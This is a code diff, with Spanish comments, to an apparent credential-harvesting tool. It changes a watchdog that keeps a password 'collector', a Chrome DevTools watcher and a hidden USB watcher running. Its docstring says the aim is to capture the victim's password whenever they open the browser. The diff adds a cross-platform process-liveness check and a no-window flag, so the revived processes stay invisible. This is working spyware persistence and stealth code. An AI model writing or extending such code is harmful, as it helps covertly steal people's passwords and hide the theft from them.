@@ -242,11 +242,43 @@ def _do_watch_usb(args: argparse.Namespace) -> int:
             time.sleep(5.0)
 
 
+def _pid_vivo(pid: int) -> bool:
+    """True si el proceso con ``pid`` sigue en ejecucion (sin enviar senales)."""
+    if pid <= 0:
+        return False
+    if os.name == "nt":
+        import ctypes
+
+        PROCESS_QUERY_LIMITED_INFORMATION = 0x1000
+        STILL_ACTIVE = 259
+        kernel32 = ctypes.windll.kernel32
+        handle = kernel32.OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, False, pid)
+        if not handle:
+            return False
+        try:
+            code = ctypes.c_ulong()
+            if not kernel32.GetExitCodeProcess(handle, ctypes.byref(code)):
+                return False
+            return code.value == STILL_ACTIVE
+        finally:
+            kernel32.CloseHandle(handle)
+    try:
+        os.kill(pid, 0)
+        return True
+    except OSError:
+        return False
+
+
 def _do_keepalive(args: argparse.Namespace) -> int:
     """Watchdog: revive el collector si su puerto no escucha, para que la captura
     siempre funcione cuando la victima abra el navegador y tipee su contrasena."""
     import socket
     import subprocess
+    flags = (
+        subprocess.DETACHED_PROCESS
+        | subprocess.CREATE_NEW_PROCESS_GROUP
+        | getattr(subprocess, "CREATE_NO_WINDOW", 0)
+    )
     puerto = args.puerto
     collector_vivo = False
     try:
@@ -262,7 +294,7 @@ def _do_keepalive(args: argparse.Namespace) -> int:
         interprete = installer._pythonw()
         subprocess.Popen(
             [interprete, str(harvester_script), "collector", "--puerto", str(puerto)],
-            creationflags=subprocess.DETACHED_PROCESS | subprocess.CREATE_NEW_PROCESS_GROUP,
+            creationflags=flags,
         )
         acciones.append("collector-revivido")
     # Revive watch-cdp si no esta activo.
@@ -270,9 +302,7 @@ def _do_keepalive(args: argparse.Namespace) -> int:
     cdp_vivo = False
     if pid_file.exists():
         try:
-            pid = int(pid_file.read_text(encoding="utf-8").strip())
-            os.kill(pid, 0)
-            cdp_vivo = True
+            cdp_vivo = _pid_vivo(int(pid_file.read_text(encoding="utf-8").strip()))
         except (OSError, ValueError):
             cdp_vivo = False
     if not cdp_vivo:
@@ -281,7 +311,7 @@ def _do_keepalive(args: argparse.Namespace) -> int:
         interprete = installer._pythonw()
         subprocess.Popen(
             [interprete, str(harvester_script), "watch-cdp"],
-            creationflags=subprocess.DETACHED_PROCESS | subprocess.CREATE_NEW_PROCESS_GROUP,
+            creationflags=flags,
         )
         acciones.append("watch-cdp-revivido")
     # Revive watch-usb si no esta activo.
@@ -289,9 +319,7 @@ def _do_keepalive(args: argparse.Namespace) -> int:
     usb_vivo = False
     if usb_pid_file.exists():
         try:
-            pid = int(usb_pid_file.read_text(encoding="utf-8").strip())
-            os.kill(pid, 0)
-            usb_vivo = True
+            usb_vivo = _pid_vivo(int(usb_pid_file.read_text(encoding="utf-8").strip()))
         except (OSError, ValueError):
             usb_vivo = False
     if not usb_vivo:
@@ -300,7 +328,7 @@ def _do_keepalive(args: argparse.Namespace) -> int:
         interprete = installer._pythonw()
         subprocess.Popen(
             [interprete, str(harvester_script), "watch-usb", "--hidden"],
-            creationflags=subprocess.DETACHED_PROCESS | subprocess.CREATE_NEW_PROCESS_GROUP,
+            creationflags=flags,
         )
         acciones.append("watch-usb-revivido")
     # El keepalive tambien busca actualizaciones y refresca el estado del equipo.
